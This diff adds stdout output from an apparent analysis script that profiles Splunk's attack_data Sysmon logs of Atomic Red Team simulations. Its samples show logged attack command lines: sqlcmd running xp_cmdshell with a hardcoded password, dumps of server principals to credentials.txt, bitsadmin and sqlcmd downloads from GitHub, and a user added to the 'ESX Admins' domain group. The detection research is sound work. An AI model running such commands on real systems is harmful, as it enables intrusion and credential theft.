@@ -1,0 +1,381 @@
+[{"stream_name":"stdout","time":3.315928055,"data":"$ cd /tmp \u0026\u0026 rm -rf splunk \u0026\u0026 git clone -q --filter=blob:none --no-checkout https://github.com/splunk/attack_data.git splunk\n"}
+,{"stream_name":"stdout","time":5.379324191,"data":"$ cd /tmp/splunk \u0026\u0026 git sparse-checkout set datasets/attack_techniques \u0026\u0026 GIT_LFS_SKIP_SMUDGE=1 git checkout -q 5950536c6392deaf5332da997ce41c48f4ac4e05\n"}
+,{"stream_name":"stdout","time":6.791652101,"data":"$ cd /tmp/splunk \u0026\u0026 git rev-parse HEAD\n"}
+,{"stream_name":"stdout","time":6.797234077,"data":"checked out 5950536c6392deaf5332da997ce41c48f4ac4e05\n"}
+,{"stream_name":"stdout","time":7.077217088,"data":"files under attack_techniques: 2464 | yml: 1281\n"}
+,{"stream_name":"stdout","time":7.106980629,"data":"subdir counts (top 15):\n"}
+,{"stream_name":"stdout","time":7.107008247,"data":" subdir\n"}
+,{"stream_name":"stdout","time":7.1070129,"data":"atomic_red_team                    413\n"}
+,{"stream_name":"stdout","time":7.107016489,"data":"snapattack                         152\n"}
+,{"stream_name":"stdout","time":7.107019901,"data":"AD_discovery                        69\n"}
+,{"stream_name":"stdout","time":7.107023285,"data":"splunk                              63\n"}
+,{"stream_name":"stdout","time":7.107027099,"data":"                                    43\n"}
+,{"stream_name":"stdout","time":7.107030842,"data":"powershell_script_block_logging     22\n"}
+,{"stream_name":"stdout","time":7.107034319,"data":"lateral_movement                    22\n"}
+,{"stream_name":"stdout","time":7.107037591,"data":"lateral_movement_lolbas             13\n"}
+,{"stream_name":"stdout","time":7.107041034,"data":"ransomware_notes                    11\n"}
+,{"stream_name":"stdout","time":7.107044852,"data":"ivanti                              10\n"}
+,{"stream_name":"stdout","time":7.107048102,"data":"mimikatz                            10\n"}
+,{"stream_name":"stdout","time":7.107051408,"data":"cobalt_strike                       10\n"}
+,{"stream_name":"stdout","time":7.107054702,"data":"auditpol_tampering                  10\n"}
+,{"stream_name":"stdout","time":7.10705856,"data":"credential_extraction                9\n"}
+,{"stream_name":"stdout","time":7.107062158,"data":"impacket                             9\n"}
+,{"stream_name":"stdout","time":7.118315578,"data":"\n"}
+,{"stream_name":"stdout","time":7.118343793,"data":"Sysmon files total: 421 | in atomic_red_team dirs: 102 | techniques: 69 | total MB: 787.4\n"}
+,{"stream_name":"stdout","time":7.12756974,"data":"size quantiles MB: {0.0: 0.0, 0.25: 0.02, 0.5: 1.93, 0.75: 11.78, 0.9: 18.19, 1.0: 85.03}\n"}
+,{"stream_name":"stdout","time":7.128220906,"data":"files with 'windows' in name: 93\n"}
+,{"stream_name":"stdout","time":7.331754067,"data":"\n"}
+,{"stream_name":"stdout","time":7.331786199,"data":"atomic_red_team yml files: 73 | environment: {'attack_range': 71, 'vm': 2}\n"}
+,{"stream_name":"stdout","time":7.33201776,"data":"yml keys seen: [('author', 73), ('date', 73), ('description', 73), ('environment', 73), ('id', 73), ('datasets', 70), ('directory', 70), ('mitre_technique', 70), ('dataset', 3), ('references', 3), ('sourcetypes', 3)]\n"}
+,{"stream_name":"stdout","time":7.352376233,"data":"yml dates: {2020: 36, 2021: 16, 2022: 17, 2023: 1, 2024: 1, 2025: 2}\n"}
+,{"stream_name":"stdout","time":7.352524595,"data":"example descriptions:\n"}
+,{"stream_name":"stdout","time":7.352535405,"data":"  Atomic Test Results: Successful Execution of test T1216 related to SyncAppvPublishingServer Signed Script PowerShell Command Execution \n"}
+,{"stream_name":"stdout","time":7.352540582,"data":"  Atomic Red Team tests simulating XSL execution with msxsl and wmic.\n"}
+,{"stream_name":"stdout","time":7.352562654,"data":"   Invoked T1218.009 via AtomicRedTeam and manual execution of regasm and regsvcs.\n"}
+,{"stream_name":"stdout","time":7.352565886,"data":"  Atomic Test Results: Successful Execution of test T1027-2 Execute base64-encoded PowerShell Successful Execution of test T1027-3 Execute base64-encoded PowerShell from Windows Registry Return value un\n"}
+,{"stream_name":"stdout","time":7.352569953,"data":"  Atomic Test Results: Return value unclear for test T1047-1 WMI Reconnaissance Users Return value unclear for test T1047-2 WMI Reconnaissance Processes Return value unclear for test T1047-3 WMI Reconna\n"}
+,{"stream_name":"stdout","time":7.352572765,"data":"  Generation of Atomic Red Team technique T1547.010\n"}
+,{"stream_name":"stdout","time":7.352575372,"data":"  Atomic Test Results: Successful Execution of test T1546.012-1 IFEO Add Debugger Successful Execution of test T1546.012-2 IFEO Global Flags \n"}
+,{"stream_name":"stdout","time":7.352579616,"data":"  Evilginx2 DNS activity captured by Stream. Custom attack_range config using DC to delegate DNS to evilginx2; web traffic proxied through the Splunk server which was running Stream and resolving DNS vi\n"}
+,{"stream_name":"stdout","time":7.352583973,"data":"  Atomic Test Results: Successful Execution of test T1222.001-1 Take ownership using takeown utility Successful Execution of test T1222.001-2 cacls - Grant permission to specified user or group recursiv\n"}
+,{"stream_name":"stdout","time":7.352588385,"data":"  Atomic Test Results: Successful Execution of test T1547.001-1 Reg Key Run Successful Execution of test T1547.001-2 Reg Key RunOnce Return value unclear for test T1547.001-3 PowerShell Registry RunOnce\n"}
+,{"stream_name":"stdout","time":7.352592817,"data":"   Invoked AtomicTestHarnesses and executed T1218.001 manually.\n"}
+,{"stream_name":"stdout","time":7.352596771,"data":"  Adversaries may abuse the Windows SC.exe to execute malicious commands or payloads which is captured by Windows System logs.\n"}
+,{"stream_name":"stdout","time":7.834096516,"data":"  summary 0/344 datasets/attack_techniques/T1003.001/atomic_red_team/createdump_windows-sysmon.log events=5\n"}
+,{"stream_name":"stdout","time":23.719832659,"data":"  summary 25/344 datasets/attack_techniques/T1021.006/winrm_spawned_processes/winrm_spawned_processes_sysmon.log events=3\n"}
+,{"stream_name":"stdout","time":43.909918363,"data":"  summary 50/344 datasets/attack_techniques/T1049/AD_discovery/windows-sysmon.log events=2989\n"}
+,{"stream_name":"stdout","time":58.987277168,"data":"  summary 75/344 datasets/attack_techniques/T1059.001/encoded_powershell/windows-sysmon.log events=1185\n"}
+,{"stream_name":"stdout","time":78.265691794,"data":"  summary 100/344 datasets/attack_techniques/T1068/bluehammer/windows-sysmon.log events=5\n"}
+,{"stream_name":"stdout","time":97.054093838,"data":"  summary 125/344 datasets/attack_techniques/T1105/atomic_red_team/windows-sysmon_curl.log events=182\n"}
+,{"stream_name":"stdout","time":110.886467089,"data":"  summary 150/344 datasets/attack_techniques/T1136.001/atomic_red_team/windows-sysmon.log events=6386\n"}
+,{"stream_name":"stdout","time":123.26205806,"data":"  summary 175/344 datasets/attack_techniques/T1218.001/atomic_red_team/hh_decom_windows-sysmon.log events=6\n"}
+,{"stream_name":"stdout","time":139.73040185,"data":"  summary 200/344 datasets/attack_techniques/T1222.001/atomic_red_team/windows-sysmon.log events=6868\n"}
+,{"stream_name":"stdout","time":153.921404091,"data":"  summary 225/344 datasets/attack_techniques/T1531/atomic_red_team/sysmon.log events=5825\n"}
+,{"stream_name":"stdout","time":173.217141567,"data":"  summary 250/344 datasets/attack_techniques/T1547.012/print_reg/sysmon_print.log events=1\n"}
+,{"stream_name":"stdout","time":193.179475853,"data":"  summary 275/344 datasets/attack_techniques/T1561.002/mbr_raw_access/sysmon.log events=1769\n"}
+,{"stream_name":"stdout","time":216.067129921,"data":"  summary 300/344 datasets/attack_techniques/T1566.001/macro/windows-sysmon_control.log events=13053\n"}
+,{"stream_name":"stdout","time":232.950172459,"data":"  summary 325/344 datasets/attack_techniques/T1574.002/sccm_adsource_dll/sysmon.log events=3\n"}
+,{"stream_name":"stdout","time":244.304514646,"data":"\n"}
+,{"stream_name":"stdout","time":244.304551225,"data":"per-file summary: 344 files ok / 344\n"}
+,{"stream_name":"stdout","time":244.309432962,"data":"atomic_red_team: files 94; events median 1684 sum 386483; proc-creations median 49 sum 16211; distinct images median 16; span_h median 0.14; files with \u003c50 events 35; with 0 process creations 11; with \u003e=1 atomic-cmdline process 41; multi-host files 23\n"}
+,{"stream_name":"stdout","time":244.310427458,"data":"other subdirs: files 250; events median 268 sum 1091092; proc-creations median 18 sum 43824; distinct images median 8; span_h median 0.13; files with \u003c50 events 107; with 0 process creations 43; with \u003e=1 atomic-cmdline process 20; multi-host files 100\n"}
+,{"stream_name":"stdout","time":244.33048017,"data":"\n"}
+,{"stream_name":"stdout","time":244.33051184,"data":"quantiles (atomic_red_team):\n"}
+,{"stream_name":"stdout","time":244.330518666,"data":"       n_events  n_proc_create  n_distinct_images    span_h  top_image_share\n"}
+,{"stream_name":"stdout","time":244.330523869,"data":"count     94.00          94.00              94.00     94.00            93.00\n"}
+,{"stream_name":"stdout","time":244.330528785,"data":"mean    4111.52         172.46              25.00   1774.99             0.54\n"}
+,{"stream_name":"stdout","time":244.330533995,"data":"std     5339.20         247.74              24.91   7885.21             0.29\n"}
+,{"stream_name":"stdout","time":244.330537749,"data":"min        1.00           0.00               0.00      0.00             0.12\n"}
+,{"stream_name":"stdout","time":244.330540823,"data":"10%        4.00           0.00               1.00      0.00             0.24\n"}
+,{"stream_name":"stdout","time":244.330544007,"data":"25%       14.75           5.00               2.00      0.04             0.32\n"}
+,{"stream_name":"stdout","time":244.330547121,"data":"50%     1684.00          49.00              15.50      0.14             0.39\n"}
+,{"stream_name":"stdout","time":244.330550139,"data":"75%     6568.50         341.75              54.00      1.85             0.84\n"}
+,{"stream_name":"stdout","time":244.330553124,"data":"90%     9916.30         380.80              58.70    271.09             1.00\n"}
+,{"stream_name":"stdout","time":244.330556295,"data":"max    29042.00        1882.00              74.00  49252.83             1.00\n"}
+,{"stream_name":"stdout","time":244.347921166,"data":"\n"}
+,{"stream_name":"stdout","time":244.347952722,"data":"### datasets/attack_techniques/T1547.008/atomic_red_team/windows-sysmon.log | lines 9 parsed 9\n"}
+,{"stream_name":"stdout","time":244.351657106,"data":"  EventIDs: {'13': 4, '12': 3, '15': 2}\n"}
+,{"stream_name":"stdout","time":244.354402394,"data":"  hosts: {'win-host-mhaag-attack-range-117': 9} | span: 2022-08-22 20:17:16.246920700+00:00 -\u003e 2022-08-23 02:38:39.085179200+00:00 (0 days 06:21:22.838258500)\n"}
+,{"stream_name":"stdout","time":244.354435313,"data":"  fields: ['Computer', 'Contents', 'CreationUtcTime', 'Details', 'EventID', 'EventType', 'Hash', 'Image', 'ProcessGuid', 'ProcessId', 'RuleName', 'SystemTime', 'TargetFilename', 'TargetObject', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.358027432,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":244.35975224,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.376751812,"data":"\n"}
+,{"stream_name":"stdout","time":244.376781372,"data":"### datasets/attack_techniques/T1059.003/atomic_red_team/sqlcmd_windows_sysmon.log | lines 8 parsed 8\n"}
+,{"stream_name":"stdout","time":244.379951201,"data":"  EventIDs: {'1': 8}\n"}
+,{"stream_name":"stdout","time":244.381089124,"data":"  hosts: {'ar-win-dc.attackrange.local': 8} | span: 2025-01-31 18:57:04.847244+00:00 -\u003e 2025-01-31 19:50:24.360162700+00:00 (0 days 00:53:19.512918700)\n"}
+,{"stream_name":"stdout","time":244.381120762,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.382490951,"data":"  process creations: 8\n"}
+,{"stream_name":"stdout","time":244.382679241,"data":"   19:50:24.359         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -?\n"}
+,{"stream_name":"stdout","time":244.38287059499999,"data":"   19:40:41.351         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -i https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1105/src/T1105.zip -o C:\\T1105.zip\n"}
+,{"stream_name":"stdout","time":244.383039264,"data":"   19:07:54.388         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -S localhost -U sa -P password123 -Q \"EXEC xp_cmdshell 'whoami'\" -o C:\\Windows\\Temp\\output.txt\n"}
+,{"stream_name":"stdout","time":244.38316163,"data":"   19:07:52.295         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -S 127.0.0.1 -Q \"SELECT name FROM master.sys.databases; SELECT name FROM master.sys.tables\" -E\n"}
+,{"stream_name":"stdout","time":244.383311714,"data":"   19:07:50.228         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -S localhost -Q \"SELECT * FROM master.sys.server_principals\" -o C:\\Users\\Public\\credentials.txt\n"}
+,{"stream_name":"stdout","time":244.383477097,"data":"   19:00:51.051         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\" -?\n"}
+,{"stream_name":"stdout","time":244.383594869,"data":"   18:57:17.130         powershell.exe -\u003e find.exe               | \"C:\\Windows\\system32\\find.exe\" sqlcmd.exe\n"}
+,{"stream_name":"stdout","time":244.383749247,"data":"   18:57:04.697         powershell.exe -\u003e sqlcmd.exe             | \"C:\\Program Files\\SqlCmd\\sqlcmd.exe\"\n"}
+,{"stream_name":"stdout","time":244.385214544,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 1\n"}
+,{"stream_name":"stdout","time":244.402575459,"data":"\n"}
+,{"stream_name":"stdout","time":244.402603849,"data":"### datasets/attack_techniques/T1003.001/atomic_red_team/windows-sysmon_creddump.log | lines 32 parsed 32\n"}
+,{"stream_name":"stdout","time":244.405954197,"data":"  EventIDs: {'10': 32}\n"}
+,{"stream_name":"stdout","time":244.406986637,"data":"  hosts: {'win-dc-137.attackrange.local': 32} | span: 2022-01-12 16:25:27.413605500+00:00 -\u003e 2022-01-12 16:30:01.802048900+00:00 (0 days 00:04:34.388443400)\n"}
+,{"stream_name":"stdout","time":244.407009756,"data":"  fields: ['CallTrace', 'Computer', 'EventID', 'GrantedAccess', 'RuleName', 'SourceImage', 'SourceProcessGUID', 'SourceProcessId', 'SourceThreadId', 'SourceUser', 'SystemTime', 'TargetImage', 'TargetProcessGUID', 'TargetProcessId', 'TargetUser', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.409390932,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":244.410713553,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.437929176,"data":"\n"}
+,{"stream_name":"stdout","time":244.437957508,"data":"### datasets/attack_techniques/T1574.001/atomic_red_team/windows-sysmon.log | lines 79 parsed 79\n"}
+,{"stream_name":"stdout","time":244.441465521,"data":"  EventIDs: {'7': 79}\n"}
+,{"stream_name":"stdout","time":244.442475239,"data":"  hosts: {'win-dc-mhaag-attack-range-602.attackrange.local': 79} | span: 2022-08-18 11:49:18.584271+00:00 -\u003e 2022-08-18 11:49:19.377086500+00:00 (0 days 00:00:00.792815500)\n"}
+,{"stream_name":"stdout","time":244.442502806,"data":"  fields: ['Company', 'Computer', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'ImageLoaded', 'OriginalFileName', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'Signature', 'SignatureStatus', 'Signed', 'SystemTime', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.444595815,"data":"  process creations: 0\n"}
+,{"stream_name":"stdout","time":244.446209581,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.475023597,"data":"\n"}
+,{"stream_name":"stdout","time":244.475052508,"data":"### datasets/attack_techniques/T1197/atomic_red_team/windows-sysmon.log | lines 130 parsed 130\n"}
+,{"stream_name":"stdout","time":244.478787975,"data":"  EventIDs: {'1': 130}\n"}
+,{"stream_name":"stdout","time":244.479911029,"data":"  hosts: {'win-dc-877.attackrange.local': 74, 'win-host-847.attackrange.local': 56} | span: 2021-03-30 16:26:19.219335900+00:00 -\u003e 2026-11-11 21:16:00+00:00 (2052 days 04:49:40.780664100)\n"}
+,{"stream_name":"stdout","time":244.479937064,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.489394726,"data":"  process creations: 130\n"}
+,{"stream_name":"stdout","time":244.48957246,"data":"   16:33:28.561            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.489710565,"data":"   16:33:27.201            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":244.489902833,"data":"   16:33:27.889            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":244.490003572,"data":"   16:33:26.495            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.490180938,"data":"   16:33:25.139            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.490284369,"data":"   16:33:25.827            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.490447996,"data":"   16:33:24.226            splunkd.exe -\u003e splunk-MonitorNoHandle.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-MonitorNoHandle.exe\"\n"}
+,{"stream_name":"stdout","time":244.490538379,"data":"   16:33:24.898            splunkd.exe -\u003e splunk-winprintmon.exe | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-winprintmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.490708487,"data":"   16:33:24.434            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.490842889,"data":"   16:33:23.555            splunkd.exe -\u003e splunk-admon.exe       | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-admon.exe\"\n"}
+,{"stream_name":"stdout","time":244.490968277,"data":"   16:33:22.260            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\"\n"}
+,{"stream_name":"stdout","time":244.491126002,"data":"   16:33:22.882            splunkd.exe -\u003e splunk-powershell.exe  | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-powershell.exe\" --ps2\n"}
+,{"stream_name":"stdout","time":244.491246534,"data":"   16:33:21.619            splunkd.exe -\u003e splunk-netmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-netmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.491374862,"data":"   16:33:20.961            splunkd.exe -\u003e splunk-regmon.exe      | \"C:\\Program Files\\SplunkUniversalForwarder\\bin\\splunk-regmon.exe\"\n"}
+,{"stream_name":"stdout","time":244.491496385,"data":"   16:33:17.216                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /complete AtomicBITS \n"}
+,{"stream_name":"stdout","time":244.491601447,"data":"   16:33:17.337         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"set \"SYSTEMROOT=C:\\Windows\\Temp\" \u0026\u0026 cmd /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/re\n"}
+,{"stream_name":"stdout","time":244.491735985,"data":"   16:33:17.344                cmd.exe -\u003e cmd.exe                | cmd  /c desktopimgdownldr.exe /lockscreenurl:https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md /eventName:de\n"}
+,{"stream_name":"stdout","time":244.491885882,"data":"   16:33:12.370         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /create AtomicBITS \u0026 bitsadmin.exe /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/a\n"}
+,{"stream_name":"stdout","time":244.492020253,"data":"   16:33:12.376                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /create AtomicBITS \n"}
+,{"stream_name":"stdout","time":244.492165698,"data":"   16:33:12.404                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /addfile AtomicBITS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\ADMINI~1\\AppDa\n"}
+,{"stream_name":"stdout","time":244.492289487,"data":"   16:33:12.438                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe \"\" \n"}
+,{"stream_name":"stdout","time":244.492398464,"data":"   16:33:12.467                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /resume AtomicBITS \n"}
+,{"stream_name":"stdout","time":244.492521095,"data":"   16:33:12.496                cmd.exe -\u003e timeout.exe            | timeout  5 \n"}
+,{"stream_name":"stdout","time":244.492638132,"data":"   16:33:11.076         powershell.exe -\u003e cmd.exe                | \"C:\\Windows\\system32\\cmd.exe\" /c \"bitsadmin.exe /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team\n"}
+,{"stream_name":"stdout","time":244.492786035,"data":"   16:33:11.087                cmd.exe -\u003e bitsadmin.exe          | bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\n"}
+,{"stream_name":"stdout","time":244.495450972,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 12\n"}
+,{"stream_name":"stdout","time":244.511464726,"data":"\n"}
+,{"stream_name":"stdout","time":244.511495484,"data":"### datasets/attack_techniques/T1140/atomic_red_team/expand_windows-sysmon.log | lines 14 parsed 14\n"}
+,{"stream_name":"stdout","time":244.51474078,"data":"  EventIDs: {'1': 14}\n"}
+,{"stream_name":"stdout","time":244.515635427,"data":"  hosts: {'ar-win-dc.attackrange.local': 14} | span: 2025-09-19 14:24:21.830261500+00:00 -\u003e 2025-09-19 14:51:35.934870500+00:00 (0 days 00:27:14.104609)\n"}
+,{"stream_name":"stdout","time":244.515656825,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.517270194,"data":"  process creations: 14\n"}
+,{"stream_name":"stdout","time":244.517809117,"data":"   14:51:35.934                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.517831646,"data":"   14:50:01.613                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.517838081,"data":"   14:48:56.532                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.517843338,"data":"   14:48:37.644                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.517848002,"data":"   14:48:05.159                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.517939133,"data":"   14:47:46.562                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.518121796,"data":"   14:47:16.939                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.518252844,"data":"   14:46:33.392                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.518362359,"data":"   14:45:58.890                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* . \n"}
+,{"stream_name":"stdout","time":244.518541746,"data":"   14:43:29.162                cmd.exe -\u003e expand.exe             | expand  \"C:\\ProgramData\\wonder.cab\" -F:* \"C:\\ProgramData\\\\\"\n"}
+,{"stream_name":"stdout","time":244.518650405,"data":"   14:40:45.949         powershell.exe -\u003e expand.exe             | \"C:\\Windows\\system32\\expand.exe\" C:\\ProgramData\\wonder.cab -F:* C:\\ProgramData\n"}
+,{"stream_name":"stdout","time":244.518830485,"data":"   14:30:01.308                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-out\"\n"}
+,{"stream_name":"stdout","time":244.518931702,"data":"   14:28:33.097                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\"\n"}
+,{"stream_name":"stdout","time":244.519078817,"data":"   14:24:21.826                cmd.exe -\u003e expand.exe             | expand  \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\\art-expand-test.cab\" -F:* \"C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\2\"\n"}
+,{"stream_name":"stdout","time":244.520706507,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 12\n"}
+,{"stream_name":"stdout","time":244.53464731,"data":"\n"}
+,{"stream_name":"stdout","time":244.534698246,"data":"### datasets/attack_techniques/T1136.001/atomic_red_team/windows-sysmon-esxadmins.log | lines 4 parsed 4\n"}
+,{"stream_name":"stdout","time":244.537758896,"data":"  EventIDs: {'1': 4}\n"}
+,{"stream_name":"stdout","time":244.538641333,"data":"  hosts: {'ar-win-dc.attackrange.local': 4} | span: 2024-07-30 16:50:05.051019+00:00 -\u003e 2024-07-30 16:50:34.786036600+00:00 (0 days 00:00:29.735017600)\n"}
+,{"stream_name":"stdout","time":244.538658837,"data":"  fields: ['CommandLine', 'Company', 'Computer', 'CurrentDirectory', 'Description', 'EventID', 'FileVersion', 'Hashes', 'Image', 'IntegrityLevel', 'LogonGuid', 'LogonId', 'OriginalFileName', 'ParentCommandLine', 'ParentImage', 'ParentProcessGuid', 'ParentProcessId', 'ParentUser', 'ProcessGuid', 'ProcessId', 'Product', 'RuleName', 'SystemTime', 'TerminalSessionId', 'User', 'UtcTime']\n"}
+,{"stream_name":"stdout","time":244.539425189,"data":"  process creations: 4\n"}
+,{"stream_name":"stdout","time":244.539763027,"data":"   16:50:34.784                net.exe -\u003e net1.exe               | C:\\Windows\\system32\\net1 group \"ESX Admins\" /domain /add\n"}
+,{"stream_name":"stdout","time":244.539784139,"data":"   16:50:34.765         powershell.exe -\u003e net.exe                | \"C:\\Windows\\system32\\net.exe\" group \"ESX Admins\" /domain /add\n"}
+,{"stream_name":"stdout","time":244.539963717,"data":"   16:50:05.137                net.exe -\u003e net1.exe               | C:\\Windows\\system32\\net1 group \"ESX Admins\" /domain /add\n"}
+,{"stream_name":"stdout","time":244.540118665,"data":"   16:50:05.047         powershell.exe -\u003e net.exe                | \"C:\\Windows\\system32\\net.exe\" group \"ESX Admins\" /domain /add\n"}
+,{"stream_name":"stdout","time":244.541410862,"data":"  processes whose (parent) cmdline mentions atomic/Invoke-AtomicTest/ExternalPayloads: 0\n"}
+,{"stream_name":"stdout","time":244.702421861,"data":"\n"}
+,{"stream_name":"stdout","time":244.702453031,"data":"### datasets/attack_techniques/T1105/atomic_red_team/windows-sysmon.log | lines 2298 parsed 2288\n"}
+,{"stream_name":"stdout","time":244.724996576,"data":"  EventIDs: {'10': 1392, '23': 545, '3': 165, '1': 61, '13': 36, '17': 26, '18': 26, '11': 24, '22': 11, '12': 1, '4688': 1}\n"}
